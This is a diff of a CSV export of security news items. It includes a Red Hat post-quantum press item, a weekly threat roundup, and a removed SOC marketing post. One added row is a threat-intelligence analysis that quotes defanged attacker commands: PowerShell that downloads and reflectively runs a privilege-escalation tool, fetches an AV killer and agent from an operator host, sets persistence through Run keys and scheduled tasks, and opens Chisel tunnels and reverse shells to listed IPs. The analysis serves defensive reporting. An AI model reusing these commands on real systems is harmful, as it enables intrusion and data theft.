+$f='C:\Users\Public\' + [guid]::NewGuid().ToString().Substring(0,6) + '.exe'Invoke-WebRequest -Uri 'hxxps://github[.]com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe' -OutFile $f -UseBasicParsing -TimeoutSec 45$asm=[Reflection.Assembly]::Load([byte[]]([IO.File]::ReadAllBytes($f)))$a=[string[]]@('-cmd','powershell -nop -w hidden -enc <base64>')$asm.EntryPoint.Invoke($null, @(,$a))
+
+Defense evasion and persistence (T1562.001, T1547.001, T1053.005)
+
+One chain, delivered as an -EncodedCommand, runs end to end (condensed):
+
+iwr 'hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/avkiller_2d.zip' -OutFile (Join-Path $d 'a.zip')Expand-Archive ...; Start-Process (Join-Path $d 'zoom.exe') -WindowStyle HiddenStart-Sleep -Seconds 60iwr 'hxxps://179[.]43[.]175[.]22[.]nip[.]io/dl/v8agent.exe' -OutFile 'C:\ProgramData\winsvc.exe'Set-ItemProperty <HKCU and HKLM>\Software\Microsoft\Windows\CurrentVersion\Run -Name WinComponent -Value $f<CommonStartup>\WinComponent.lnk -> $fschtasks /create /tn WinComponent /tr $f /sc onlogon /fschtasks /create /tn WinUpdate /tr $f /sc onstart /ru SYSTEM /rl HIGHEST /fschtasks /create /tn WinWatchdog /tr $f /sc minute /mo 5 /f
+
+The 60 second sleep gives the AV killer time to act before the agent lands. The script reports each step with ARTEX-P5-* status strings (RUN, LNK, DONE, FILE, SIZE, PROC, NET), which carry the name of the ARTEX AI-assisted pentest framework SentinelOne has reported being abused in this campaign, and finishes by checking that the agent is running and has TCP connections. nip.io is a wildcard DNS service that resolves a hostname to the IP embedded in it, which gives the operator a TLS-capable name for a bare IP.
+
+One cluster closes the door behind it. We saw a PowerShell script tagged NEMGUARD staged on compromised servers. It exploits the server from the inside: it requests the flaw on the host's own addresses and, where the exploit still works, sends a second injected page that uses reflection to set the runtime's cached UseLegacyPathHandling switch to false, which closes the exploit route in memory until the application restarts. It re-tests every five minutes, prints a NEMGUARD-HEARTBEAT line and uses the user agent nemesiis-local-guard. We cannot tell whether this is an operator locking out rivals or an unsanctioned attempt at mitigation.
+
+Monetisation (T1496)
+
+Cryptomining appears in several forms: an XMRig build as C:\ProgramData\netsrv.exe; a miner DLL (wdcache.dll) delivered as a gzip and base64 blob and expanded in place; and m63.exe downloaded as zz.exe, followed by a check for a conhost.exe child running from Temp to confirm the miner started.
+
+Discovery, command and control, and lateral movement (T1482, T1049, T1572, T1219, T1041)
+
+echo NM=%COMPUTERNAME% U=%USERDOMAIN% & reg query ""HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters"" | findstr /i ""domain nv"" & nltest /dsgetdc:%USERDOMAIN% & sc query ntds | findstr /i ""STATE"" & net user /domain >nul 2>&1 && echo DOMQ=OKnetstat -ano -p tcp | findstr LISTENINGnltest /domain_trustsC:\ProgramData\ag834_chisel.exe client 194[.]165[.]16[.]156:18443 R:... (reverse forwards to internal 389, 88, 636, 3268, 445)
+
+The sc query ntds check tells the operator whether the web server is itself a domain controller. The Chisel client exposes LDAP, Kerberos, LDAPS, the global catalog and SMB on the internal network to the operator. Other channels we observed include a PowerShell TcpClient reverse shell (rb.ps1) to 129[.]226[.]91[.]205:8081, a raw TCP reverse shell to 82[.]158[.]201[.]28:4541, AnyDesk from hxxp://185[.]163[.]204[.]100/AnyDeskSetup.exe, a Nim-based agent (FinalNimAgent.exe), and whoami output base64-encoded and POSTed with Invoke-RestMethod to hxxp://164[.]90[.]129[.]155/.
+
+We also saw a relay-style channel. The first command prints NEMESIIS-HIT, fetches boot.ps1.txt from /c2.ashx?op=getbuild with an X-C2-Key header and runs it with -Parent and -Src arguments naming the server it came from. The same path was served from many addresses, which suggests compromised hosts serve the next hop, though we have not recovered the script to confirm it.
+
+A PowerShell implant that calls itself BackHole Beacon v2 disables AMSI, speaks raw HTTP over TcpClient with an XOR routine and carries its own SOCKS5 listener. Its server is the IP that hosts the AnyDesk installer above. One operator also tested an HttpListener on hxxp://+:80/Temporary_Listen_Addresses/, a default HTTP.sys reservation any user can bind, which would let the application pool identity se [truncated for CSV - full text is in the JSON export]",first-party,1,full
 2f2169fcce1d,2f2169fcce1d,2026-12-18 10:56 UTC,General Security News,SentinelOne,Help Net Security,Other/General,Article,Red Hat offers free readiness review to kick-start post-quantum migration,https://www.helpnetsecurity.com/2026/12/18/red-hat-pqc-readiness-review/,Red Hat has announced the global availability of the Post-Quantum Cryptography (PQC) Readiness Review from Red Hat Consulting,"Red Hat has announced the global availability of the Post-Quantum Cryptography (PQC) Readiness Review from Red Hat Consulting. This no-cost, expert-led engagement is designed to help organizations evaluate current Red Hat infrastructure and establish a practical path to quantum readiness.
 
 While fault-tolerant quantum computers are still emerging, the risk to enterprise data is already active with “harvest now, decrypt later” activities. Through this attack vector, adversaries can intercept and store encrypted traffic today to decrypt it once quantum capabilities mature.
@@ -22,6 +328,7 @@ For organizations requiring deeper execution beyond the initial assessment, Red 
 To sustain long-term crypto-agility, Red Hat Consulting is backed by ongoing skill development through Red Hat Training and Certification and proactive guidance from Red Hat Security Technical Account Managers (TAMs). Additionally, Red Hat works alongside IBM to pair open hybrid cloud platform modernization with IBM’s expertise in PQC, quantum-safe technologies for discovering and assessing cryptographic risks and enterprise consulting services.
 
 “Quantum computing threats are no longer a distant theoretical concern, as encrypted data harvested today can already be at risk. This means that transitioning to post-quantum algorithms is now a strategic imperative for business resilience, not just a technological upgrade. The no-cost PQC Readiness Review helps remove the uncertainty of starting quantum-resistant implementations, helping government agencies and enterprises alike better prioritize risks, tap built-in Red Hat platform capabilities and build a sustainable roadmap to quantum readiness without starting over,” said Kevin Sherry, vice president, Red Hat Services, Red Hat.",press,1,full
+2c0c70320221,c4020d571070,2026-12-18 07:40 UTC,General Security News,SentinelOne,Google News: SonicWall,Network Security,Article,Best Firewall Solutions for Startups: Top 10 Ranked & Compared (2027),https://news.google.com/rss/articles/CBMikAFBVV95cUxPRDlEdWNsWExZeENOam9rZURhV1VHbm1fbVpBQW43MzRHWTJRdW1JNlhDRU0wRU9GX05vTjU4YU5WNDJVc1N4WTh1eGtCTklQeF9QU2hwUEl6eU5MQmc1anBJQ2FmOWVnWTRnV1FVV0hRbExESlhkUTNCN3FsWGg2bUl6UGdQYWZjdmdtQXNJdUvSAZYBQVVfeXFMTVl5S2NNOXR2c09maWNtSXliZFRRVE1PMWNqU3JOc2tUUk5kRmRzNnpSa0VZNE9TTnA0VUpSaU1XOGJFd3ptQmMxWkVOZTl0QnNYVkNzUWRfc3FicHh5czExSWJ4N2ZwQW1kX2lFeWpCM0pIcHJPT2FLQ05vbzl5em40UkFBaDE2bTM5ZlcwMm5XY3gxQllB?oc=5,,,aggregator,0,none
 95bfb247acbc,95bfb247acbc,2026-12-17 14:39 UTC,General Security News,SentinelOne,Cloudflare skills (commits/main),Other/General,Article,docs(agents-sdk): link to the current webhook quick start (#310),https://github.com/cloudflare/skills/commit/7d75cd65aafa46b251bbf1eb1ec935a6fd924660,Only then parse the same body and use authenticated payload data to determine the target agent,"docs(agents-sdk): link to the current webhook quick start (#310) · cloudflare/skills@7d75cd6 · GitHub
 
 You signed in with another tab or window. Reload to refresh your session. You signed out in another tab or window. Reload to refresh your session. You switched accounts on another tab or window. Reload to refresh your session. Dismiss alert
@@ -1581,7 +1888,6 @@ Explore All Posts by Aaron Linskens
 Tags
 
 secure software supply chain software bill of materials Software Supply Chain bill of materials CycloneDX Sonatype Guide quantum cryptography CBOM cryptography bill of materials",first-party,1,full
-c486ded4bf5f,c486ded4bf5f,2026-12-09 16:21 UTC,General Security News,SentinelOne,Google News: KPMG,N/A,Article,Alex Zagnetko: Responsible AI practices start with general reasoning and common sense,https://news.google.com/rss/articles/CBMiqwFBVV95cUxPU0FNUjc3ekZlUkVXZlpxRWpfWjJOTy1Dc3RYaUZhUVBOZjZoWmN2UmFPX2VVTzBMc0tQMVdtb0RtZHJ4RE1RTVBUajZ2eV9ncnVLc2FLTnNlQkpMcmFJeW1FaVpCUGhaS3hzY3BNanZ4V1JhQXU3T2FrOXduM3I4eTNtWnpoUnkxelF0Q0dyLUU3MDBDVTR1dVh1OUllZzM2ZjIxcW9xWkp5Xzg?oc=5,,,aggregator,0,none
 c566308bebb1,c566308bebb1,2026-12-08 17:14 UTC,Product & Roadmap,SentinelOne,AWS Security Blog,Cloud Risk Management; Compliance Management,Article,2026 ISO and CSA STAR certificates now available with two additional services,https://aws.amazon.com/blogs/security/2026-iso-and-csa-star-certificates-now-available-with-two-additional-services/,The objective of the audit was to enable AWS to expand their ISO and CSA STAR certifications to include two additional services,"Amazon Web Services (AWS) successfully completed an onboarding audit with no findings for ISO 9001:2015, 27001:2022, 27017:2015, 27018:2019, 27701:2019, 20000-1:2018, and 22301:2019, and Cloud Security Alliance (CSA) STAR Cloud Controls Matrix (CCM) v4.0.
 
 EY Certify Point auditors conducted the audit and reissued the certificates on August 24, 2026. The objective of the audit was to enable AWS to expand their ISO and CSA STAR certifications to include two additional services. The ISO standards cover areas including quality management, information security, cloud security, privacy protection, service management, and business continuity. The certifications demonstrate AWS’s commitment to maintaining robust security controls and protecting customer data across our services.
@@ -1967,6 +2273,45 @@ The advisory highlights severe risks surrounding firmware signatures and hardwar
 The mitigation from NSA directs national security operators to specify Commercial National Security Algorithm (CNSA) 2.0 in acquisitions, audit cryptographic dependencies, and work towards a goal of retiring vulnerable legacy systems by 2030.
 
 To quickly reduce exposure, the agency recommends upgrading network connections to TLS 1.3 and turning on quantum-resistant trust anchors. SentinelOne customers can identify the TLS versions currently present in their environment, providing a valuable starting point for inventory mapping.",first-party,1,full
+18d211718ccb,18d211718ccb,2026-12-04 06:47 UTC,General Security News,SentinelOne,SentinelOne Blog,Identity Security Posture Management; Vulnerability Management; Mobile Security; Threat Intelligence,Article,"The Good, the Bad and the Ugly in Cybersecurity - Week 48 (2026)",https://www.sentinelone.com/blog/the-good-the-bad-and-the-ugly-in-cybersecurity-week-48-8/,"The source that first flagged the event has said that the incident was strictly confined to unclassified environments, emphasizing that classified operations, analytical...","The Good | Police Disrupt Illegal Streaming Services & WhatsApp Patches Three Mobile Flaws
+
+Law enforcement agencies from 11 nations partnered with Europol, INTERPOL, and others to disrupt 57 illegal IPTV streaming services this week. Across Europe, these syndicates operated 321 pirate websites drawing over 7.3 million visits annually. The effort was coordinated by Europol's Intellectual Property Crime Coordinated Coalition (IPC3), a multi-agency operation formed in 2016 to target criminal providers selling unauthorized access to premium broadcasts, films, and live sports.
+
+European Audiovisual Anti-Piracy Alliance (AAPA) assessments estimate €4.83 billion in annual losses for legitimate European broadcasters alongside €1.08 billion in lost tax revenues. Pivoting toward disrupting these financial infrastructures, investigators collaborated with cryptocurrency analysts from Binance, Coinbase, and Chainalysis to trace digital transactions. Since then, authorities have identified key operators and followed cross-border blockchain payment trails, uncovering more than €26 million in illicit cryptocurrency transfers.
+
+Also this week, Meta-owned WhatsApp has addressed three security vulnerabilities, including an Android defect suspected of active exploitation in targeted scam campaigns. Tracked as CVE-2026-23871, the vulnerability stemmed from incomplete validation of external ad-reply URLs within WhatsApp for Android before version 2.26.17.4. The issue allowed crafted “Click-to-WhatsApp” messages to force recipient devices to render attacker-controlled media, leaking victim IP addresses to external servers.
+
+Developers also fixed CVE-2026-102769, an SQL injection vulnerability in Android clients. Triggered by malformed order-detail messages from unofficial clients, the flaw could delete local files and leak database information via timing side channels.
+
+Additionally, WhatsApp patched CVE-2026-44908, a trust-validation defect in Meta AI's confidential computing infrastructure across Android, iOS, and macOS platforms. While the flaw risked hardware root-of-trust bypasses, public transparency ledger audits confirmed no exploitation occurred.
+
+The Bad | Com-Affiliated Hackers Hijack Cloud Accounts via Vishing for Data Extortion
+
+Threat actors affiliated with The Com cybercrime ecosystem are executing widespread voice phishing (aka vishing) campaigns to compromise corporate cloud environments and steal sensitive records to extort organizations across the globe.
+
+According to a new report, the intrusions have already hit financial services, healthcare, legal, and technology sectors throughout the U.S., the U.K., and Australia since August 2026. In September, researchers identified a new cluster focused specifically on healthcare, pharmaceutical, and medical organizations.
+
+The attack lifecycle begins with vishing where operators pose as internal IT help desk technicians and contact employees on corporate workstations and personal mobile devices under the guise of resolving urgent authentication issues. Threat actors direct victims to spoofed single sign-on portals hosted on customized domains.
+
+Backed by adversary-in-the-middle (AitM) phishing kits such as Doko's Panel, the portals act as AitM proxies that intercept login credentials, session cookies, and multi-factor authentication (MFA) approvals in real time. Underground syndicates actively support these operations through a vishing-as-a-service model, recruiting native English speakers via Telegram to conduct targeted calling campaigns.
+
+Once inside, adversaries establish multi-layered persistence across cloud infrastructure. Attackers register unauthorized MFA devices, frequently reusing identical mobile hardware profiles across victim tenants, while provisioning temporary cloud credentials and approving rogue third-party OAuth applications. The attackers then modify mailbox forwarding rules, suppress security alert events, and route administrative traffic through residential proxies to conceal illicit actions.
+
+Rather than deploying traditional ransomware payloads, syndicates leverage native cloud utilities, Python automation scripts, and the Microsoft Graph SDK to rapidly siphon data from SharePoint, OneDrive, and corporate mailboxes. Intruders then contact staff directly through Microsoft Teams and internal email, demanding ransom payments on Tor-hosted negotiation portals.
+
+The Ugly | Hackers Reportedly Use ARTEX AI to Breach CIA Intelligence System
+
+Unknown threat actors have reportedly compromised an open-source intelligence analysis system (OSINT) used by the CIA, deploying the ARTEX AI pentesting framework to breach federal systems. The cyberattack is said to have reached unclassified infrastructure across the Office of the Director of National Intelligence (ODNI) and the National Geospatial-Intelligence Agency.
+
+Though the CIA has yet to comment on the incident, there have so far been no reports of classified information being exposed. The source that first flagged the event has said that the incident was strictly confined to unclassified environments, emphasizing that classified operations, analytical products, and mission-critical databases remained unaffected.
+
+However, just hours after the reports on CIA intrusion, the Treasury Department's Financial Crimes Enforcement Network (FinCEN) disclosed that it was investigating unauthorized access to a limited subset of its systems.
+
+As the nation's primary financial intelligence unit safeguarding the economy against illicit activities, FinCEN collects and analyzes suspicious activity reports and Bank Secrecy Act filings submitted by financial institutions nationwide. Post discovery of the unauthorized access, the bureau took select systems offline as a precaution, disrupting automated batch filing services, including the Secure Data Transfer Mode (SDTM) protocol commonly used by major banks.
+
+FinCEN issued a relief order, extending filing deadlines through December 30 for covered reports originally due between November 18 and December 29. FBI, CISA, and third-party forensic examiners investigating so far note that ongoing examinations have uncovered no evidence of compromises to beneficial ownership registries or Bank Secrecy Act repositories.
+
+These breaches follow a series of other recent cyber intrusions targeting US federal agencies, including a breach of the Office of Foreign Assets Control (OFAC) by PRC-backed actors and attacks on the FBI’s National Crime Information Center (NCIC) and its recruitment website, FBIjobs.gov.",first-party,1,full
 284f1f670957,284f1f670957,2026-12-04 04:00 UTC,"Policy, Legal & Compliance",SentinelOne,Snyk Blog,AI Security,Article,NSA Advises Inventorying Your Cryptography First: Here's How to Start Today,https://snyk.io/blog/nsa-post-quantum-cryptography-inventory-cbom/,"And as NSA puts it, ""adversaries are already collecting encrypted information to decrypt once the capabilities become available","Snyk Code now flags quantum-vulnerable cryptography in the code you write. A new Snyk Labs toolkit maps the cryptography your services inherit, so when an algorithm breaks, you know what's exposed and whether the fix is a config change or an upgrade.
 
 Quantum-vulnerable cryptography hides in two places
@@ -2402,55 +2747,6 @@ You are cautioned not to place undue reliance on these forward-looking statement
 
 Any forward-looking statements made in this publication are based on our beliefs and assumptions that we believe to be reasonable as of the date hereof. You should not rely upon forward-looking statements as predictions of future events. Except to the extent required by law, we undertake no obligation to update these forward-looking statements to reflect new information or future events.",first-party,1,full
 ca8c045a20af,ca8c045a20af,2026-12-02 22:26 UTC,General Security News,SentinelOne,Google News: EY,N/A,Article,Responsible AI became the star of the 2026 World Cup,https://news.google.com/rss/articles/CBMinAFBVV95cUxNNDdVZkhjeWNmcWNaaF9DWEpFT0Fzb21uaC1LX3ByblVodVNGX202OEtOeHVud2ExcXVXN1poek9rNDdlRWlQTHlRWmZtVUl3dF9XRXg4Y3h4ZzJQWEhvRllLM2hlUW9rZ0dzTHhFaVNuM2V2cmJnNE1URFU2MFNoNy1BWU51T0I2clVnWDFXN1UxdHpCTkNiNlZPVXE?oc=5,,,aggregator,0,none
-7beb4478c1db,7beb4478c1db,2026-12-02 18:42 UTC,General Security News,SentinelOne,SentinelOne Blog,AI Security; Data Security Posture Management; Endpoint Security,Article,"Agents in the SOC: Data You Own, Verdicts You Can Inspect, Limits You Set",https://www.sentinelone.com/blog/agents-in-the-soc-data-you-own-verdicts-you-can-inspect-limits-you-set/,"Gartner® defines integrated security operations center (ISOC) systems as ""a converged technology approach to performing threat detection, investigation, and response (TDIR)...","Three Questions to Ask Before You Trust an Autonomous SOC
-
-Every security vendor promises a SOC that runs itself. The pitch sounds the same from a ten-person startup and a public company, down to the word autonomous.
-
-Alerts keep rising, and teams do not grow to match. Raw noise and manual response consume the hours analysts need for hunting and judgment. This fatigue predates the AI-assisted zero days and agentic threats of recent months. The fire was already raging. AI is new fuel. Security leaders now ask less about what the technology can do and more about whether they can trust it.
-
-Redefining SOC Tooling
-
-SIEM, SOAR, and manual processes have anchored the SOC for years. Walk the halls of RSAC and Black Hat and you notice a sea change. Platform vendors are building or buying their way into next-generation SIEM, automation, data pipelines, and agentic investigation. Many startups claim a working AI SOC.Analysts have noticed. Gartner® defines integrated security operations center (ISOC) systems as ""a converged technology approach to performing threat detection, investigation, and response (TDIR) through a suite of integrated technologies from a single vendor.""¹ We believe the placement of SentinelOne® as a Visionary in the 2026 Gartner Magic Quadrant™ for Integrated Security Operations Center Systems reflects a decision we made early: the SOC performs best as one connected system.Frost & Sullivan designated SentinelOne a Visionary Leader in the Frost Radar™: AI Security Operations Centers, 2026, recognizing vendors with a strong balance of innovation and growth. We believe it reflects a design choice: show how each verdict was reached, and leave consequential decisions with analysts.Separate tools run by separate teams are becoming one platform that gathers evidence, reaches a verdict, and acts inside limits people set. SIEM, automation, and data pipelines are capabilities of that platform, not products to stitch together. SentinelOne delivers that platform as Singularity™ ASOC.Regardless of your preferred framing, there are three questions SecOps teams need to ask when evaluating these new platforms and approaches. Put them to any vendor, including us.
-
-Question 1: What It Sees and Who Controls the Data
-
-A model is only as good as what it can see. Security teams spent a decade fragmenting visibility across endpoint tools, identity systems, network logs, and cloud consoles. A new interface on top of fragmented tools leaves the gaps in place.Start at the source. Our Behavioral AI and Static AI engines judge activity on the endpoint or workload where it happens. Telemetry gathered first-hand carries context that data pulled in later often lacks. Then ask who controls the data. The Singularity Platform's data pipelines normalize, enrich, and route security data on the way in. Every downstream system then works from clean signal. AI SIEM keeps that data in hot storage, immediately searchable whether a signal is ten minutes or ten days old.Your data stays yours. Purple AI® models never train on it, and it is never shared with foundation model providers or other organizations.
-
-Purple AI Agentic Investigation reads from that foundation. It starts automatically when an alert meets criteria your team sets, so no analyst has to ask first. It collects the evidence, correlates it across sources, and reconstructs the attack timeline.Check what a vendor sees first-hand and what arrives from partners. For us, first-hand means endpoint, cloud workload, and identity telemetry from our own sensors. Integrations bring in third-party data, and Purple AI reasons over both.That data arrives normalized in the Open Cybersecurity Schema Framework (OCSF). We will walk the source list against your stack. On cost, AI SIEM ingests large volumes without forcing early filtering, so you control spend without dropping data. The data sets the ceiling on the verdict.
-
-Question 2: Why It Reached a Verdict
-
-When an alert closes, the board, an auditor, or your own analyst will ask why three weeks later. ""The model said so"" does not survive that conversation. Look for a chain of custody for the verdict. It records what was checked, what was found, and where the evidence ran thin.Purple AI Agentic Investigation delivers action-oriented verdicts: True Positive, False Positive, or Inconclusive. Each arrives with the evidence behind it, a reconstructed attack timeline, and a human-readable Verdict Justification. It explains how Purple AI reached its verdict, so your analysts can verify the logic inside the Singularity Platform.Inconclusive means review. The evidence did not support a clear call, so your analysts take it from there.Lucas Ferreyra of Frost & Sullivan described it this way in November: ""SentinelOne's Autonomous SOC builds on its solid detection and response foundation, using agentic investigation to connect security signals, explain what happened, and guide incident resolution… By showing analysts how each verdict was reached and giving them control over consequential decisions, SentinelOne helps organizations scale security operations efficiently while maintaining clear accountability.""²We build to that standard. Ask to see one closed alert and the evidence behind its verdict. We will show you one on your own alerts, with its evidence and Verdict Justification. Analysts can challenge the reasoning and review the timeline.
-
-Question 3: Who Sets the Limits
-
-Speed matters only when control comes with it. The CISO's question is what the system may do, under which conditions, and who decided. When automation fires, it should fire because someone on your team made that call.Investigation and response share one governed loop. Purple AI investigates and delivers the verdict, and automation in the Singularity Platform carries out governed response.It executes only the actions you pre-approved, under the conditions you defined, and the audit trail records each one. Your team owns those boundaries, and they cap the blast radius of any wrong call.Take a critical alert. Agentic Investigation has already collected the evidence and returned a True Positive with a timeline. If your policy allows containment for that verdict, the platform's automation runs the approved playbook and the audit trail records each step. The analyst who picks it up finds a documented decision and the option to escalate.If policy does not allow containment, or the verdict is Inconclusive, the case waits for an analyst. Watch this closed loop run in Live Attack, Zero Queue.
-
-When an auditor or board member asks who authorized an action, the answer is a policy and a log. Analysts move from working every alert to setting policy and reviewing exceptions. They also set the acceptable risk and the authority the system has to act.Check which actions the system takes without asking, and who approved them. Ours acts only on what your team pre-approved and gains new permissions only when your team changes the policy.
-
-Autonomy Today
-
-Our maturity model, which we revisited after 18 months of deployments, runs from Level 0 to Level 4. Partial Autonomy (Level 3) is where we operate today. The system acts within conditions you set, and outside them people take control. High Autonomy (Level 4) is the future we build toward: the system handles well-understood threats alone and surfaces ambiguous ones.We state the level plainly because the word autonomous gets stretched. A vendor should be able to tell you which stage its product runs at today and how much it has run. Purple AI Agentic Investigation has run more than 425,000 investigations.John Paul Lonie, Head of Security Operations at Iress: ""With the ever-expanding nature of cyber threats, the number of alerts is only going up. Between Wayfinder Elite, Purple AI, and agentic investigations, our team is able to do much, much more than they've ever been able to before.""We are still building, and this post describes what runs today, with Level 4 next. We will claim Level 4 only when evidence supports it. Ask us to show what runs today on your own alerts and data. Or start with the Agentic Investigation demo, which runs from alert to verdict.
-
-Ask Us the Same Three Questions
-
-Put these to every platform you evaluate, ours included. Ask what it sees and who controls the data, why it reached a verdict, and who sets the limits.The answers show what runs without your analysts today and what you can grow into. Buy the autonomy you can verify. See Singularity ASOC in Action today.
-
-References
-
-¹ Gartner, Magic Quadrant for Integrated Security Operations Center Systems, Angel Berrios, Kevin Schmidt, Eric Ahlm, 24 November 2026.
-
-² Lucas Ferreyra, Frost & Sullivan, November 16, 2026.
-
-Disclaimers
-
-Gartner does not endorse any company, vendor, product or service depicted in its publications, and does not advise technology users to select only those vendors with the highest ratings or other designation. Gartner publications consist of the opinions of Gartner's business and technology insights organization and should not be construed as statements of fact. Gartner disclaims all warranties, expressed or implied, with respect to this publication, including any warranties of merchantability or fitness for a particular purpose.
-
-GARTNER is a trademark of Gartner, Inc. and/or its affiliates. Magic Quadrant is a trademark of Gartner, Inc. and/or its affiliates. Frost Radar is a trademark of Frost & Sullivan.
-
-All third-party product names, logos, and brands mentioned in this publication are the property of their respective owners and are for identification purposes only. Use of these names, logos, and brands does not imply affiliation, endorsement, sponsorship, or association with the third party.
-
-This blog post may contain forward-looking statements. Please refer to the Forward-Looking Statements section in our most recent quarterly earnings press release for important information about the risks associated with forward-looking statements, including the risk factors discussed in our most recent quarterly report on Form 10-Q and other filings with the U.S. Securities and Exchange Commission.",first-party,1,full
 fb9405c77887,fb9405c77887,2026-12-02 14:00 UTC,"Policy, Legal & Compliance",SentinelOne,SentinelLabs,Other/General,Article,"LABScon26 Replay | Chips on the Move: Export Controls, Evasion, and the Race for Compute",https://www.sentinelone.com/labs/labscon26-replay-chips-on-the-move-export-controls-evasion-and-the-race-for-compute/,"This talk speaks to threat intelligence analysts, policymakers and researchers interested in export controls, illicit procurement networks, or the geopolitics of AI compute","In this LABScon26 presentation, Melissa Griffith examines what it means when export-controlled semiconductors turn up where they should not. Her examples run from a field-programmable gate array (FPGA) recovered from Russian munitions in Ukraine to Nvidia GPUs listed on online marketplaces. Successive rounds of export controls against Russia, Iran and China have not stopped the chips moving, and policymakers want to know how worried they should be.
 
 Melissa argues that the debate has been stuck between two positions. One treats chip diversion as a geostrategic emergency, and the other dismisses it as a routine enforcement problem. She separates the strategic decision to impose controls from the tactical work of enforcing them, and asks how far success at one level carries over to the other.
@@ -2830,45 +3126,6 @@ Learn how the Delinea Platform reduces standing privilege and authorizes each pr
 Delinea Platform Powered by Delinea Iris AI
 
 Reduce risk across human and machine identities with intelligent, centralized authorization.",first-party,1,full
-18d211718ccb,18d211718ccb,2026-11-27 14:00 UTC,General Security News,SentinelOne,SentinelOne Blog,Identity Security Posture Management; Vulnerability Management; Mobile Security; Threat Intelligence,Article,"The Good, the Bad and the Ugly in Cybersecurity - Week 48 (2026)",https://www.sentinelone.com/blog/the-good-the-bad-and-the-ugly-in-cybersecurity-week-48-8/,"The source that first flagged the event has said that the incident was strictly confined to unclassified environments, emphasizing that classified operations, analytical...","The Good | Police Disrupt Illegal Streaming Services & WhatsApp Patches Three Mobile Flaws
-
-Law enforcement agencies from 11 nations partnered with Europol, INTERPOL, and others to disrupt 57 illegal IPTV streaming services this week. Across Europe, these syndicates operated 321 pirate websites drawing over 7.3 million visits annually. The effort was coordinated by Europol's Intellectual Property Crime Coordinated Coalition (IPC3), a multi-agency operation formed in 2016 to target criminal providers selling unauthorized access to premium broadcasts, films, and live sports.
-
-European Audiovisual Anti-Piracy Alliance (AAPA) assessments estimate €4.83 billion in annual losses for legitimate European broadcasters alongside €1.08 billion in lost tax revenues. Pivoting toward disrupting these financial infrastructures, investigators collaborated with cryptocurrency analysts from Binance, Coinbase, and Chainalysis to trace digital transactions. Since then, authorities have identified key operators and followed cross-border blockchain payment trails, uncovering more than €26 million in illicit cryptocurrency transfers.
-
-Also this week, Meta-owned WhatsApp has addressed three security vulnerabilities, including an Android defect suspected of active exploitation in targeted scam campaigns. Tracked as CVE-2026-23871, the vulnerability stemmed from incomplete validation of external ad-reply URLs within WhatsApp for Android before version 2.26.17.4. The issue allowed crafted “Click-to-WhatsApp” messages to force recipient devices to render attacker-controlled media, leaking victim IP addresses to external servers.
-
-Developers also fixed CVE-2026-102769, an SQL injection vulnerability in Android clients. Triggered by malformed order-detail messages from unofficial clients, the flaw could delete local files and leak database information via timing side channels.
-
-Additionally, WhatsApp patched CVE-2026-44908, a trust-validation defect in Meta AI's confidential computing infrastructure across Android, iOS, and macOS platforms. While the flaw risked hardware root-of-trust bypasses, public transparency ledger audits confirmed no exploitation occurred.
-
-The Bad | Com-Affiliated Hackers Hijack Cloud Accounts via Vishing for Data Extortion
-
-Threat actors affiliated with The Com cybercrime ecosystem are executing widespread voice phishing (aka vishing) campaigns to compromise corporate cloud environments and steal sensitive records to extort organizations across the globe.
-
-According to a new report, the intrusions have already hit financial services, healthcare, legal, and technology sectors throughout the U.S., the U.K., and Australia since August 2026. In September, researchers identified a new cluster focused specifically on healthcare, pharmaceutical, and medical organizations.
-
-The attack lifecycle begins with vishing where operators pose as internal IT help desk technicians and contact employees on corporate workstations and personal mobile devices under the guise of resolving urgent authentication issues. Threat actors direct victims to spoofed single sign-on portals hosted on customized domains.
-
-Backed by adversary-in-the-middle (AitM) phishing kits such as Doko's Panel, the portals act as AitM proxies that intercept login credentials, session cookies, and multi-factor authentication (MFA) approvals in real time. Underground syndicates actively support these operations through a vishing-as-a-service model, recruiting native English speakers via Telegram to conduct targeted calling campaigns.
-
-Once inside, adversaries establish multi-layered persistence across cloud infrastructure. Attackers register unauthorized MFA devices, frequently reusing identical mobile hardware profiles across victim tenants, while provisioning temporary cloud credentials and approving rogue third-party OAuth applications. The attackers then modify mailbox forwarding rules, suppress security alert events, and route administrative traffic through residential proxies to conceal illicit actions.
-
-Rather than deploying traditional ransomware payloads, syndicates leverage native cloud utilities, Python automation scripts, and the Microsoft Graph SDK to rapidly siphon data from SharePoint, OneDrive, and corporate mailboxes. Intruders then contact staff directly through Microsoft Teams and internal email, demanding ransom payments on Tor-hosted negotiation portals.
-
-The Ugly | Hackers Reportedly Use ARTEX AI to Breach CIA Intelligence System
-
-Unknown threat actors have reportedly compromised an open-source intelligence analysis system (OSINT) used by the CIA, deploying the ARTEX AI pentesting framework to breach federal systems. The cyberattack is said to have reached unclassified infrastructure across the Office of the Director of National Intelligence (ODNI) and the National Geospatial-Intelligence Agency.
-
-Though the CIA has yet to comment on the incident, there have so far been no reports of classified information being exposed. The source that first flagged the event has said that the incident was strictly confined to unclassified environments, emphasizing that classified operations, analytical products, and mission-critical databases remained unaffected.
-
-However, just hours after the reports on CIA intrusion, the Treasury Department's Financial Crimes Enforcement Network (FinCEN) disclosed that it was investigating unauthorized access to a limited subset of its systems.
-
-As the nation's primary financial intelligence unit safeguarding the economy against illicit activities, FinCEN collects and analyzes suspicious activity reports and Bank Secrecy Act filings submitted by financial institutions nationwide. Post discovery of the unauthorized access, the bureau took select systems offline as a precaution, disrupting automated batch filing services, including the Secure Data Transfer Mode (SDTM) protocol commonly used by major banks.
-
-FinCEN issued a relief order, extending filing deadlines through December 30 for covered reports originally due between November 18 and December 29. FBI, CISA, and third-party forensic examiners investigating so far note that ongoing examinations have uncovered no evidence of compromises to beneficial ownership registries or Bank Secrecy Act repositories.
-
-These breaches follow a series of other recent cyber intrusions targeting US federal agencies, including a breach of the Office of Foreign Assets Control (OFAC) by PRC-backed actors and attacks on the FBI’s National Crime Information Center (NCIC) and its recruitment website, FBIjobs.gov.",first-party,1,full
